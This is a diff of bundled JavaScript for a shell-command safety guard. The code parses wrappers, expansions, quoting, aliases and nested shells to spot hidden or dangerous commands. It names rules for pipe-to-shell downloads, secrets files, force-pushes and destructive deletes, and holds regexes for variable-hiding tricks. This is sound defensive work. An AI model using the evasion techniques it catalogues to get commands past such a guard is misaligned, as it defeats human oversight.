+var SAFETY_MODULE, MAX_CONFIG_BYTES, SHELLS, ASSIGNMENT, SHELL_VALUE_OPTIONS, ShellSyntaxError, COMPOUND_ENDS, OPEN, COMMA, CLOSE, MARKERS, MAX_WORDS$1, MAX_WORD_LENGTH, NUMERIC_RANGE, LETTER_RANGE, UV_RUN_VALUES, RUNS_SCRIPT, WRAPPERS, ALL_WRAPPERS, MAX_EXPANSIONS, MAX_WORDS, DEFINITION, REFERENCE, ARGUMENTS, SEVERAL_WORDS, ALL_WORDS, isSet$1, inOrder, Expander, EXEC_ACTIONS, LEADING_FLAG, endsExec, NAME$1, PLAIN, MAX_WRITTEN, OF_THE_SHELL, HIDES_NAMES, HIDES_IN_QUOTES, SETS_NAMES, MENTION, unquoted, namesAt, replaceNames, KnownValues, Statements, ESCAPE_LETTERS, ESCAPED, LITERAL_ESCAPES, NUMERIC_ESCAPE, METACHARACTERS, QUOTING_CHARACTERS, DOUBLE_QUOTE_ESCAPES, BACKTICK_ESCAPES, BRACE_DEPTH, BRACE_SYNTAX, UNQUOTED_IFS, EXPANSION_START, WORD_PARTS, WordReader, MAX_NESTING, OPERATORS, REDIRECTS, OUTPUT_REDIRECTS, RESERVED_WORDS, EMPTY_PARENS_END, MATH, ARRAY_INDEX, Parser, MAX_SCRIPT_DEPTH$1, MAX_ARGV, MAX_SCRIPT_TEXT, MAX_BRACE_WORK, MAX_ALIAS_ROUNDS, PROGRAM_IN_FOLDER, TOP_LEVEL, SCRIPT_PROGRAMS, HOME_ANCHORS, HOME_PARENTS, SYSTEM_DIRS, HOME_PREFIX, PROJECT_PREFIX, WORKING_FOLDER_PREFIX, ANCHORED_PREFIX, DRIVE, CYGDRIVE, isHomeAnchor, isWildcard, isUpward, segmentMatches, holdsProtected, isRelative, ELSEWHERE, DISCARDS_WORK, UNCHECKED, skipsGates, HOOKS_PATH, RUNS_PROGRAM, GIT_ALIAS, HOOKS_PATH_KEY, ALIAS_KEY, CLEAN_UNGUARDED, SAFE_KEYS, SAFE_SECTION, PAGERS, EDITORS, PROGRAM_VARIABLE, EXPORTERS, LISTED, PATTERN, EXPANDS, SWAPS, textOf, UNCONFIRMED, SETTERS, SETTINGS, ACTIVATES, SETS_FOLDER, NOT_AS_WRITTEN, DANGEROUS_DELETE, UNSEEN_DELETE, NAME_FILTERS, PATH_FILTERS, LOGIC, DELETING_PROGRAMS, FILTER_STRENGTH, stronger, isXargsRm, guardFile, GUARD_FILES, equal, NO_VERIFY, HUSKY_OFF, FORCE_PUSH, FORCE_MAIN, LEASE_UNNAMED, REMOTE_DELETE, OUTSIDE_REPO, RUNS_ARGUMENT, GLOBAL_VALUE_OPTIONS, COMMIT_VALUES, targetsMainBranch, targetsCurrentBranch, judgeOutput, judgeGrep, SUBCOMMANDS, GIT_WRITERS, TOP, GUARD_FILES_CHANGED, PROJECT_REPLACED, CHANGERS, RSYNC_VALUES, COPY_VALUES, COPIERS, IN_PLACE_EDITORS, IN_PLACE, TARGET_DIRECTORY, matchesUnlessHidden, CURL, WGET, DOWNLOADERS, baseName, urlName, RUNS_INPUT, KEY, NAME, LOAD, PY_VALUE, PY_STATEMENT, FS, STDIN_ARG, NODE_READ, PERL_REGEX, RUBY_REGEX, whole, SAFE_CODE, DATA_MODULES, REACHES_OUT, IMPORTS, OTHER_SYS, onlyPrints, INTERPRETERS, LETTER_ROLES, WORD_ROLES, ONLY_A_NAME, LEADING_DIGITS, UNKNOWN_PROGRAM$1, isOption, attachedValue, nextValue, PIPE_TO_SHELL, RUN_DOWNLOADED, DOWNLOAD_INTO_CODE, MAYBE_DOWNLOAD, UNCHECKED_CODE, isLiteralDownload, PIPED_SCRIPT, ECHO_OPTION, HIDDEN, producersOf, ENV_FILE, ENV_TEMPLATE, UNKNOWN_PROGRAM, ARRAY_PROGRAM, GITHUB_DELETE, WORLD_WRITABLE, SECRETS_FILE, PUBLISH, SUDO, PUBLISH_COMMANDS, STAGE_ACTIONS, PRIVILEGED, ENV_FILE_NAMES, GH_VALUES, sudoRule, splitEntries, DELETES_DATA, DELETES_TABLE, RUNNER, DELETES, MAX_FOLDERS, CHANGES_FOLDER, OPTION, STACK_ROTATION, onlyDefines, MAX_SCRIPT_DEPTH, PROGRAM_RULES, ANY_PROGRAM_RULES, COMMAND_RULES, MAX_COMMAND_LENGTH, MAX_ENTRIES, MAX_ENTRY_LENGTH, WRITES_AUTHORED_TEXT, AI_ATTRIBUTION, TOO_LONG, AI_AUTHORED, unreadable, sample, guardBash;
+var init_guard = __esmMin((() => {
+	init_io();
+	init_brand();
+	init_text();
+	init_project();
+	SAFETY_MODULE = "safety";
+	MAX_CONFIG_BYTES = 256e3;
+	SHELLS = wordSet("sh bash zsh dash ksh mksh pdksh oksh ash yash posh rbash fish csh tcsh");
+	ASSIGNMENT = /^[A-Za-z_]\w*\+?=/;
+	SHELL_VALUE_OPTIONS = wordList("-o +o -O +O --rcfile --init-file");
+	ShellSyntaxError = class extends Error {
+		name = "ShellSyntaxError";
+	};
+	COMPOUND_ENDS = new Map([
+		["{", "}"],
+		["if", "fi"],
+		["case", "esac"],
+		...wordList("for select while until").map((word) => [word, "done"])
+	]);
+	OPEN = "";
+	COMMA = "";
+	CLOSE = "";
+	MARKERS = new Map([
+		["{", OPEN],
+		[",", COMMA],
+		["}", CLOSE]
+	]);
+	MAX_WORDS$1 = 256;
+	MAX_WORD_LENGTH = 1024;
+	NUMERIC_RANGE = /^(-?\d{1,6})\.\.(-?\d{1,6})(?:\.\.(-?\d{1,6}))?$/;
+	LETTER_RANGE = /^([a-zA-Z])\.\.([a-zA-Z])(?:\.\.(-?\d{1,6}))?$/;
+	UV_RUN_VALUES = `
+  with with-editable with-requirements python project directory env-file extra group only-group no-group
+  package index default-index index-url extra-index-url find-links config-file cache-dir color resolution
+  prerelease exclude-newer link-mode index-strategy keyring-provider python-platform allow-insecure-host
+  upgrade-package reinstall-package refresh-package config-setting config-settings-package no-extra
+  exclude-newer-package fork-strategy no-binary-package no-build-package torch-backend
+`;
+	RUNS_SCRIPT = {
+		script: ["c", "--command"],
+		operands: 1
+	};
+	WRAPPERS = new Map([
+		...wordList("command builtin nohup setsid unbuffer noglob nocorrect busybox").map((name) => [name, {}]),
+		["sudo", takes("ugCDhprtUTR", "user group chdir host prompt role")],
+		["doas", takes("uC")],
+		["su", {
+			...takes("sgGcw", "shell group command"),
+			...RUNS_SCRIPT
+		}],
+		["env", {
+			...takes("uCS", "unset chdir split-string"),
+			script: ["S", "--split-string"],
+			joinsRest: true
+		}],
+		["exec", takes("a")],
+		["time", takes("of", "output format")],
+		["nice", takes("n", "adjustment")],
+		["timeout", {
+			...takes("sk", "signal kill-after"),
+			operands: 1
+		}],
+		["xargs", {
+			...takes("ILnPsEdaJRS", "max-args max-procs delimiter arg-file"),
+			replaces: true
+		}],
+		["stdbuf", takes("ioe", "input output error")],
+		["caffeinate", takes("wt")],
+		["chroot", {
+			...takes("", "userspec groups"),
+			operands: 1
+		}],
+		["ionice", takes("cnpPu", "class classdata pid pgid uid")],
+		["taskset", { operands: 1 }],
+		["nsenter", takes("tSG", "target setuid setgid")],
+		["arch", { words: ["-arch", "-e"] }],
+		["flock", {
+			...takes("wEc", "timeout command"),
+			...RUNS_SCRIPT
+		}],
+		["script", {
+			...takes("tc", "timing command"),
+			...RUNS_SCRIPT
+		}],
+		["watch", {
+			...takes("nq", "interval"),
+			evaluates: true
+		}],
+		["repeat", { operands: 1 }],
+		["uv", {
+			...takes("pfPC", UV_RUN_VALUES),
+			subcommand: "run",
+			stdinProgram: "python"
+		}],
+		["uvx", takes("pfPC", `${UV_RUN_VALUES} from`)]
+	]);
+	ALL_WRAPPERS = new Map([
+		...WRAPPERS,
+		["cross-env", {}],
+		["cross-env-shell", { evaluates: true }],
+		["dotenv", takes("evpc")],
+		["dotenv-cli", takes("evpc")],
+		["env-cmd", takes("efr", "environments file rc-file")],
+		["npx", {
+			...takes("pcw", "package call workspace"),
+			script: ["c", "--call"]
+		}],
+		["wsl", takes("du", "distribution user cd")]
+	]);
 	MAX_EXPANSIONS = 400;
 	MAX_WORDS = 2e4;
 	DEFINITION = /^(\w+)(\+?)=\((.*)\)$/s;
@@ -794,160 +2165,105 @@ var init_expansions = __esmMin((() => {
 			this.all.push(...made);
 		}
 	};
-}));
-function actsThrough(programs) {
-	return (token) => token === "-delete" || typeof token === "object" && programs.has(unwrap(token.exec).program);
-}
-function skipLeadingOptions(args, roots) {
-	let index = 0;
-	for (; index < args.length; index += 1) {
-		const arg = args[index] ?? "";
-		if (arg === "-f") roots.push(args[index + 1] ?? "");
-		else if (arg !== "-D" && !LEADING_FLAG.test(arg)) return index;
-		if (arg === "-f" || arg === "-D") index += 1;
-	}
-	return index;
-}
-function readRoots(args) {
-	const roots = [];
-	let index = skipLeadingOptions(args, roots);
-	for (; index < args.length && !/^[-(!)]/.test(args[index] ?? ""); index += 1) roots.push(args[index] ?? "");
-	return {
-		roots: roots.length > 0 ? roots : ["."],
-		start: index
-	};
-}
-function readTokens(args, start) {
-	const tokens = [];
-	for (let index = start; index < args.length; index += 1) {
-		const arg = args[index] ?? "";
-		if (!EXEC_ACTIONS.has(arg)) {
-			tokens.push(arg);
-			continue;
-		}
-		const exec = readExec(args, index + 1);
-		tokens.push(exec);
-		index = exec.start + exec.exec.length;
-	}
-	return tokens;
-}
-function readExec(args, start) {
-	const exec = [];
-	for (let index = start; index < args.length && !endsExec(args[index] ?? "", exec); index += 1) exec.push(args[index] ?? "");
-	return {
-		exec,
-		start
-	};
-}
-function readFindExpression(args) {
-	const { roots, start } = readRoots(args);
-	return {
-		roots,
-		tokens: readTokens(args, start)
-	};
-}
-var EXEC_ACTIONS, LEADING_FLAG, endsExec;
-var init_find_expression = __esmMin((() => {
-	init_syntax();
-	init_wrappers();
 	EXEC_ACTIONS = wordSet("-exec -execdir -ok -okdir");
 	LEADING_FLAG = /^-(?:[HLPEXdsx]+|O\d*)$/;
 	endsExec = (arg, segment) => arg === ";" || arg === "+" && segment.at(-1) === "{}";
-}));
-function decodeNumeric(match) {
-	const [, hex, utf16, utf32, octal, control] = match;
-	if (control !== void 0) return String.fromCharCode(control.charCodeAt(0) & 31);
-	const code = octal === void 0 ? parseInt(hex ?? utf16 ?? utf32 ?? "0", 16) : parseInt(octal, 8);
-	return code <= 1114111 ? String.fromCodePoint(code) : "";
-}
-function decodeEscape(tail) {
-	const numeric = NUMERIC_ESCAPE.exec(tail);
-	if (numeric) return {
-		decoded: decodeNumeric(numeric),
-		length: numeric[0].length
-	};
-	const name = tail.slice(0, 1);
-	return {
-		decoded: LITERAL_ESCAPES.has(name) ? name : ESCAPED[ESCAPE_LETTERS.indexOf(name)] ?? `\\${name}`,
-		length: 1
-	};
-}
-function decodeEscapes(text) {
-	let decoded = "";
-	let pos = 0;
-	while (pos < text.length) {
-		const backslash = text.indexOf("\\", pos);
-		if (backslash === -1) return decoded + text.slice(pos);
-		const escape = decodeEscape(text.slice(backslash + 1, backslash + 10));
-		decoded += text.slice(pos, backslash) + escape.decoded;
-		pos = backslash + 1 + escape.length;
-	}
-	return decoded;
-}
-function readAnsiCQuote(source, start) {
-	let text = "";
-	let pos = start + 2;
-	while (source[pos] !== "'") {
-		if (pos >= source.length) return { problem: "an unterminated $'...' string" };
-		if (source[pos] === "\\") {
-			const tail = source.slice(pos + 1, pos + 10);
-			if (tail.startsWith("'")) return { problem: "an escaped quote inside $'...'" };
-			const { decoded, length } = decodeEscape(tail);
-			text += decoded;
-			pos += 1 + length;
-		} else {
-			text += source[pos] ?? "";
-			pos += 1;
+	NAME$1 = /\$(?:([A-Za-z_]\w*)|\{([A-Za-z_]\w*)\})/g;
+	PLAIN = /^(?!=|$)(?:~(?=\/|$))?[\w./:@%+,=-]{0,300}$/;
+	MAX_WRITTEN = 32e3;
+	OF_THE_SHELL = /^(?:_|(?:OLD)?PWD|argv|status|reply|OPT\w+|match|MAPFILE|FUNCNAME|S?RANDOM|SECONDS|LINENO|BASH\w*|PIPESTATUS|DIRSTACK|GROUPS|\w*path|R?PS\d|R?PROMPT\d?|histchars|psvar|fignore|watch)$/i;
+	HIDES_NAMES = /\bIFS\b|\$\{[(!]|\{[A-Za-z]\.\.|\brepeat\b|\bexport\s*\(|\bfunction\s+export\b/;
+	HIDES_IN_QUOTES = /\$['"](?![\s;|&)]|$)|\$\w+["'\\]+\w/;
+	SETS_NAMES = /^(?:(?:builtin|command|exec|time|noglob|nocorrect|-\S*) )*(?:(?:eval|source|\.|trap|alias|set(?! -[eux]*(?:o pipefail)?$)|(?:un)?setopt|shopt|emulate|enable|sched|fc|z(?:mod|par|reg|for|st)\w+)(?: |$)|(?!\$\w+\/|\$\{\w+\}\/)\S*[$`{]|(?:export|readonly|declare|typeset|local|integer|float|private|unset|read|getopts|mapfile|readarray|let|vared|getln|compgen|sysread|strftime|wait|printf?(?= (?:-\S* )*-\w*v))\b[^]* (?:[-+]\w*[nm]|[^ =]*[$`*?[{]))/;
+	MENTION = /\$(?:(\w+)(?![\w[:])|\{(\w+)\}(?![[:]))|-\w*?[apvV](\w+)|(\w+)/g;
+	unquoted = (source) => source.replace(/\\\n|["'\\]/g, "");
+	namesAt = (text, pattern) => new Set([...text.matchAll(pattern)].map(([, plain, braced]) => plain ?? braced ?? ""));
+	replaceNames = (text, valueOf) => text.replace(NAME$1, (whole, plain, braced) => valueOf(plain ?? braced ?? "") ?? whole);
+	KnownValues = class {
+		given = new Map();
+		mentions;
+		assigned;
+		looped;
+		constructor(source) {
+			const text = unquoted(source);
+			this.mentions = mentionsIn(text);
+			this.assigned = namesAt(source, /(?:^|[\s;&])(\w+)=/g);
+			this.looped = namesAt(text, /\bfor[ \t]+(\w+)[ \t]+in\b/g);
+			this.give("HOME", ["~"]);
 		}
-	}
-	return {
-		text,
-		end: pos + 1
+		give(name, values, loop = []) {
+			const isSure = this.mentions.get(name) === 1 && !OF_THE_SHELL.test(name);
+			const isPlain = values.length > 0 && values.every((value) => PLAIN.test(value));
+			if (isSure && isPlain) this.given.set(name, {
+				values,
+				loop
+			});
+		}
+		read(raw) {
+			const assignments = raw.sure ? assignmentsOf(raw).map(splitAtEquals) : [];
+			for (const [name, value = ""] of assignments) if (this.assigned.has(name)) this.give(name, this.writeOut(value));
+			const [name = "", second, ...items] = raw.words.map(({ text }) => text);
+			if (second !== "in" || raw.pipes.length === 1 || !this.looped.has(name)) return;
+			const values = items.flatMap((item) => this.writeOut(item));
+			this.give(name, values, raw.pipes);
+		}
+		mayChange(raw) {
+			const words = raw.words.map(({ text }) => text).filter((text) => !isAssignment(text));
+			const command = words.join(" ");
+			const texts = this.covers(raw, words[0] ?? "") ? this.writeOut(command) : [command];
+			return texts.length === 0 || texts.some((text) => SETS_NAMES.test(text));
+		}
+		isClear(line) {
+			const text = unquoted(line);
+			const mentions = mentionsIn(text);
+			return !HIDES_NAMES.test(text) && [...this.given.keys()].every((name) => mentions.get(name) === 1);
+		}
+		covers(raw, text) {
+			const isKnown = ({ loop }) => isInside(raw, loop);
+			return !hasExpansion(replaceNames(text, (name) => {
+				const given = this.given.get(name);
+				return given && isKnown(given) ? "" : void 0;
+			}));
+		}
+		writeOut(text) {
+			let texts = [text];
+			for (const name of namesAt(text, NAME$1)) {
+				const { values } = this.given.get(name) ?? {};
+				if (values === void 0) continue;
+				if (texts.length * values.length * text.length > MAX_WRITTEN) return [];
+				texts = texts.flatMap((one) => values.map((value) => replaceNames(one, (used) => used === name ? value : void 0)));
+			}
+			return texts;
+		}
 	};
-}
-var ESCAPE_LETTERS, ESCAPED, LITERAL_ESCAPES, NUMERIC_ESCAPE;
-var init_ansi_c_quote = __esmMin((() => {
+	Statements = class {
+		sure = true;
+		seen = 0;
+		start = 0;
+		link(operator, commands) {
+			const { length } = commands;
+			if (operator === "\n" && length === this.seen) return;
+			this.seen = length;
+			if (operator === "&&") {
+				const last = commands.at(-1);
+				this.sure = last?.sure === true && assignmentsOf(last).length > 0;
+			} else if (operator.startsWith("|")) {
+				this.sure = false;
+				if (operator !== "||") this.leave(commands, length - 1);
+			} else {
+				if (operator === "&") this.leave(commands, this.start);
+				this.sure = true;
+				this.start = length;
+			}
+		}
+		leave(commands, from) {
+			for (const command of commands.slice(from)) command.sure = false;
+		}
+	};
 	ESCAPE_LETTERS = "ntrabeEfv";
 	ESCAPED = "\n	\r\x07\b\x1B\x1B\f\v";
 	LITERAL_ESCAPES = new Set("\\\"?");
 	NUMERIC_ESCAPE = /^(?:x([0-9a-fA-F]{1,2})|u([0-9a-fA-F]{1,4})|U([0-9a-fA-F]{1,8})|([0-7]{1,3})|c([\s\S]))/;
-}));
-function closingQuote(src, open) {
-	const quote = src[open];
-	for (let pos = open + 1; pos < src.length; pos += 1) if (src[pos] === "\\" && quote !== "'") pos += 1;
-	else if (src[pos] === quote) return pos;
-	return -1;
-}
-function skipPast(src, pos) {
-	const char = src[pos];
-	if (char === "\\") return pos + 2;
-	if (char !== "'" && char !== "\"" && char !== "`") return pos + 1;
-	const close = closingQuote(src, pos);
-	return close === -1 ? src.length : close + 1;
-}
-function arithmeticEnd(src, from) {
-	let depth = 0;
-	for (let pos = from; pos < src.length; pos = skipPast(src, pos)) {
-		const char = src[pos];
-		if (char === "(") depth += 1;
-		else if (char === ")" && depth > 0) depth -= 1;
-		else if (char === ")") return src[pos + 1] === ")" ? pos + 2 : void 0;
-	}
-}
-function newWord() {
-	return {
-		text: "",
-		quoted: false,
-		bare: false,
-		braces: [],
-		splits: false,
-		expands: false
-	};
-}
-var METACHARACTERS, QUOTING_CHARACTERS, DOUBLE_QUOTE_ESCAPES, BACKTICK_ESCAPES, BRACE_DEPTH, BRACE_SYNTAX, UNQUOTED_IFS, EXPANSION_START, WORD_PARTS, WordReader;
-var init_word_reader = __esmMin((() => {
-	init_ansi_c_quote();
-	init_syntax();
 	METACHARACTERS = new Set(" 	\n;&|()<>");
 	QUOTING_CHARACTERS = new Set("\\'\"");
 	DOUBLE_QUOTE_ESCAPES = new Set("$`\"\\\n");
@@ -1132,60 +2448,11 @@ var init_word_reader = __esmMin((() => {
 			return quote.text;
 		}
 	};
-}));
-function newCommand() {
-	return {
-		words: [],
-		redirects: [],
-		outputs: [],
-		heredocs: [],
-		subs: [],
-		pipes: [],
-		definesFunction: false,
-		caseSubject: false,
-		owner: ""
-	};
-}
-function newSequence(cmd, pipe, terminator) {
-	return {
-		cmd,
-		pipe,
-		skipName: false,
-		functionName: "",
-		closed: false,
-		terminator
-	};
-}
-function isDescriptorPrefix(word, next) {
-	return !word.quoted && /^\d+$/.test(word.text) && (next === "<" || next === ">");
-}
-function opensArray(word, next) {
-	return next === "(" && isAssignment(word.text) && word.text.endsWith("=");
-}
-function tokenize(source) {
-	const context = {
-		commands: [],
-		frames: [],
-		pipelines: 0
-	};
-	new Parser(source, context).parseSequence(null);
-	return context.commands;
-}
-var MAX_NESTING, OPERATORS, REDIRECTS, OUTPUT_REDIRECTS, RESERVED_WORDS, COMPOUND_ENDS, EMPTY_PARENS_END, MATH, ARRAY_INDEX, Parser;
-var init_words = __esmMin((() => {
-	init_syntax();
-	init_word_reader();
 	MAX_NESTING = 32;
 	OPERATORS = "&& &>> &> || |& ;; <<< <<- << <> <& >> >| >& & | ; < > ( ) \n".split(" ");
 	REDIRECTS = wordSet("&>> &> <<< <<- << <> <& >> >| >& < >");
 	OUTPUT_REDIRECTS = wordSet("&>> &> <> >> >| >& >");
 	RESERVED_WORDS = wordSet("! { } if then elif else fi do done while until case esac for select function coproc");
-	COMPOUND_ENDS = new Map([
-		["{", "}"],
-		["if", "fi"],
-		["case", "esac"],
-		...wordList("for select while until").map((word) => [word, "done"])
-	]);
 	EMPTY_PARENS_END = /[ \t]*\)/y;
 	MATH = /^[\w\s+*/%<>=!&|^?:,()-]*$/;
 	ARRAY_INDEX = /^\[[^\]]*\]\+?=/;
@@ -1193,6 +2460,8 @@ var init_words = __esmMin((() => {
 		pendingHeredocs = [];
 		lastWordEnd = -1;
 		mathEnd = 0;
+		head = "";
+		top = new Statements();
 		child(source) {
 			return new Parser(source, this.context);
 		}
@@ -1248,8 +2517,10 @@ var init_words = __esmMin((() => {
 			const adjacentToWord = this.lastWordEnd === this.pos;
 			this.pos += operator.length;
 			if (REDIRECTS.has(operator)) this.redirect(seq, operator);
-			else if (operator === ")" && seq.terminator === "esac") seq.cmd = newCommand();
-			else {
+			else if (operator === ")" && seq.terminator === "esac") {
+				seq.cmd = newCommand();
+				seq.inTest = false;
+			} else {
 				const [name] = seq.cmd.words;
 				const defines = operator === "(" && this.namesFunction(seq);
 				seq.cmd.definesFunction ||= defines;
@@ -1283,6 +2554,8 @@ var init_words = __esmMin((() => {
 			return EMPTY_PARENS_END.test(this.src);
 		}
 		afterCommand(seq, operator, adjacentToWord) {
+			const { commands, frames } = this.context;
+			if (operator !== "(" && frames.length === 0) this.top.link(operator, commands);
 			if (operator === "(") this.group(seq, adjacentToWord);
 			else if (operator === "|" || operator === "|&") seq.pipe.stage += 1;
 			else seq.pipe = this.newPipe();
@@ -1309,6 +2582,7 @@ var init_words = __esmMin((() => {
 			const { cmd } = seq;
 			seq.cmd = newCommand();
 			seq.skipName = false;
+			this.head = "";
 			if (cmd.words.length === 0 && cmd.redirects.length === 0) return;
 			cmd.owner = seq.functionName;
 			seq.functionName = "";
@@ -1317,6 +2591,7 @@ var init_words = __esmMin((() => {
 		record(cmd, pipe) {
 			const { frames, commands } = this.context;
 			cmd.pipes = [{ ...pipe }, ...frames.map((frame) => ({ ...frame.pipe }))];
+			cmd.sure = this.top.sure && frames.length === 0 && cmd.owner === "";
 			commands.push(cmd);
 			for (const frame of frames) frame.subs?.push(cmd);
 		}
@@ -1382,6 +2657,10 @@ var init_words = __esmMin((() => {
 			const next = this.char;
 			if (isDescriptorPrefix(word, next)) return;
 			if (opensArray(word, next)) this.readArray(seq, word);
+			if (endsHead(this.head, word, seq.cmd.words)) {
+				this.finishCommand(seq);
+				this.afterCommand(seq, ";", false);
+			}
 			if (seq.skipName) {
 				seq.skipName = false;
 				this.recordFunctionName(seq, word);
@@ -1389,7 +2668,14 @@ var init_words = __esmMin((() => {
 			else {
 				seq.cmd.words.push(word);
 				this.lastWordEnd = this.pos;
+				if (!word.quoted) this.noteTest(seq, word.text);
 			}
+		}
+		noteTest(seq, text) {
+			if (text === "[[" && seq.cmd.words.length === 1) seq.inTest = true;
+			if (text !== "]]" || !seq.inTest) return;
+			seq.inTest = false;
+			this.head = text;
 		}
 		readArray(seq, word) {
 			const items = [];
@@ -1415,163 +2701,19 @@ var init_words = __esmMin((() => {
 		}
 		addReservedWord(seq, word) {
 			const end = COMPOUND_ENDS.get(word);
+			this.head = word;
+			this.top.sure &&= word !== "!" && word !== "coproc";
 			if (end !== void 0) this.compound(seq, end);
 			else if (word === seq.terminator) seq.closed = true;
 			else seq.skipName = word === "function";
 		}
 	};
-}));
-function shellOptionsEnd(args) {
-	let index = 0;
-	for (let arg = args[index]; arg !== void 0 && /^[-+]/.test(arg); arg = args[index]) {
-		if (arg === "--" || arg === "-") return index + 1;
-		index += SHELL_VALUE_OPTIONS.includes(arg) ? 2 : 1;
-	}
-	return index;
-}
-function shellScript({ args, heredocs }) {
-	const end = shellOptionsEnd(args);
-	if (args.slice(0, end).some((option) => /^-[^-]*c/.test(option))) return args[end] ?? "";
-	return end >= args.length && heredocs.length > 0 ? heredocs.join("\n") : null;
-}
-function innerScript(command) {
-	if (command.script !== null) return command.script;
-	const read = SCRIPT_PROGRAMS.get(command.program);
-	if (read !== void 0) return read(command.args);
-	return isShell(command.program) ? shellScript(command) : null;
-}
-function workBudget() {
-	const left = {
-		text: MAX_SCRIPT_TEXT,
-		braces: MAX_BRACE_WORK
-	};
-	return (kind, amount) => {
-		left[kind] -= amount;
-		if (left[kind] < 0) throw new ShellSyntaxError("more nested or expanded text than can be inspected");
-	};
-}
-function expandWords(words, charge) {
-	const cost = (amount) => {
-		charge("braces", amount);
-	};
-	const expanded = words.flatMap((word) => expandBraces(word.text, word.braces, cost).map((text) => ({
-		...word,
-		text,
-		braces: []
-	})));
-	if (expanded.length > MAX_ARGV) tooLarge();
-	return expanded;
-}
-function normalize(raw, outer, charge, specs) {
-	const words = expandWords(raw.words, charge);
-	const argv = words.map(({ text }) => text);
-	const { programIndex, argsIndex, ...command } = unwrap(argv, specs);
-	const args = words.slice(argsIndex);
-	return {
-		...command,
-		assignments: [...outer.assignments, ...command.assignments],
-		wrappers: [...outer.wrappers, ...command.wrappers],
-		dynamicProgram: hasExpansion(argv[programIndex] ?? ""),
-		splitProgram: words[programIndex]?.splits ?? false,
-		arrayProgram: !raw.caseSubject && arrayNamesProgram(argv, programIndex),
-		splitArgs: args.some(({ splits }) => splits),
-		expands: args.map(({ expands }) => expands),
-		definesFunction: raw.definesFunction,
-		redirects: raw.redirects,
-		outputs: raw.outputs,
-		heredocs: raw.heredocs,
-		pipes: [...raw.pipes, ...outer.pipes],
-		subs: [],
-		before: [],
-		raw: {
-			...raw,
-			words
-		},
-		programIndex,
-		outer
-	};
-}
-function findExecs(command, depth, charge) {
-	const outer = {
-		...command,
-		wrappers: [...command.wrappers, "find"]
-	};
-	return readFindExpression(command.args).tokens.flatMap((token) => {
-		if (typeof token === "string") return [];
-		const start = command.raw.words.length - command.args.length + token.start;
-		const words = command.raw.words.slice(start, start + token.exec.length);
-		const exec = normalize({
-			...newCommand(),
-			words
-		}, outer, charge);
-		return [exec, ...nestedCommands(exec, depth + 1, charge)];
-	});
-}
-function nestedCommands(command, depth, charge) {
-	if (depth > MAX_SCRIPT_DEPTH$1) throw new ShellSyntaxError("shells nested too deeply");
-	const script = innerScript(command);
-	const nested = script === null ? [] : parseScript(script, command, depth + 1, charge);
-	const written = normalize(command.raw, command.outer, charge, WRAPPERS);
-	if (written.programIndex !== command.programIndex) nested.push(written);
-	return command.program === "find" ? [...nested, ...findExecs(command, depth, charge)] : nested;
-}
-function parseScript(source, outer, depth, charge) {
-	charge("text", source.length);
-	const raws = tokenize(source);
-	const normalized = new Map(raws.map((raw) => [raw, normalize(raw, outer, charge)]));
-	const commands = [];
-	for (const [raw, command] of normalized) {
-		command.subs = raw.subs.flatMap((sub) => normalized.get(sub) ?? []);
-		commands.push(command, ...nestedCommands(command, depth, charge));
-	}
-	return commands;
-}
-function aliasDefinitions(commands) {
-	return commands.filter(({ program, definesFunction }) => program === "alias" && !definesFunction).flatMap(({ args }) => args.filter((arg) => arg.includes("="))).map((definition) => {
-		const [name, value = ""] = splitAtEquals(definition);
-		return [commandName(name), value];
-	});
-}
-function withArguments(value, { args, expands }) {
-	return [value, ...args.map((arg, index) => expands[index] === true ? arg : `'${arg.replaceAll("'", `'\\''`)}'`)].join(" ");
-}
-function aliasExpansions(commands, charge) {
-	const aliases = aliasDefinitions(commands);
-	const expanded = [];
-	let uses = commands;
-	for (let round = 0; round < MAX_ALIAS_ROUNDS && aliases.length > 0 && uses.length > 0; round += 1) {
-		uses = uses.flatMap((use) => aliases.filter(([name]) => name === use.program && !use.dynamicProgram && !use.definesFunction).flatMap(([, value]) => parseScript(withArguments(value, use), use, 1, charge)));
-		expanded.push(...uses);
-	}
-	return expanded;
-}
-function parseCommands(source) {
-	const charge = workBudget();
-	const written = parseScript(source, TOP_LEVEL, 0, charge);
-	return expandCommands([...written, ...aliasExpansions(written, charge)], {
-		build: (raw, outer) => {
-			const command = normalize(raw, outer, charge);
-			return [command, ...nestedCommands(command, 1, charge)];
-		},
-		words: (items) => {
-			return expandWords(tokenize(`: ${items}`).find(({ words }) => words[0]?.text === ":")?.words ?? [], charge);
-		}
-	});
-}
-var MAX_SCRIPT_DEPTH$1, MAX_ARGV, MAX_SCRIPT_TEXT, MAX_BRACE_WORK, MAX_ALIAS_ROUNDS, TOP_LEVEL, SCRIPT_PROGRAMS;
-var init_commands = __esmMin((() => {
-	init_braces();
-	init_expansions();
-	init_find_expression();
-	init_syntax();
-	init_words();
-	init_wrapper_specs();
-	init_wrappers();
 	MAX_SCRIPT_DEPTH$1 = 8;
 	MAX_ARGV = 4096;
 	MAX_SCRIPT_TEXT = 64e3;
 	MAX_BRACE_WORK = 1e6;
 	MAX_ALIAS_ROUNDS = 4;
+	PROGRAM_IN_FOLDER = /^\$(?:\w+|\{\w+\})(?:\/[\w.@%+-]+)+$/;
 	TOP_LEVEL = {
 		assignments: [],
 		wrappers: [],
@@ -1582,159 +2724,6 @@ var init_commands = __esmMin((() => {
 		["trap", (args) => args[0] ?? ""],
 		["alias", (args) => args.map((definition) => definition.slice(definition.indexOf("=") + 1)).join("\n")]
 	]);
-}));
-function classMatcher(body) {
-	const negated = body.startsWith("!") || body.startsWith("^");
-	const members = negated ? body.slice(1) : body;
-	return (char) => {
-		let hit = false;
-		for (let index = 0; index < members.length; index += 1) {
-			const isRange = members[index + 1] === "-" && index + 2 < members.length;
-			const low = members[index] ?? "";
-			hit ||= isRange ? char >= low && char <= (members[index + 2] ?? "") : char === low;
-			if (isRange) index += 2;
-		}
-		return hit !== negated;
-	};
-}
-function closingBrackets(pattern) {
-	const closes = new Array(pattern.length + 2).fill(-1);
-	for (let index = pattern.length - 1; index >= 0; index -= 1) closes[index] = pattern[index] === "]" ? index : closes[index + 1] ?? -1;
-	return closes;
-}
-function literalToken(pattern, index) {
-	const char = pattern.charAt(index);
-	const escaped = char === "\\";
-	const literal = escaped ? pattern.charAt(index + 1) || "\\" : char;
-	return {
-		token: (candidate) => candidate === literal,
-		next: index + (escaped ? 2 : 1)
-	};
-}
-function globTokens(pattern) {
-	const closes = closingBrackets(pattern);
-	const tokens = [];
-	let index = 0;
-	while (index < pattern.length) {
-		const char = pattern.charAt(index);
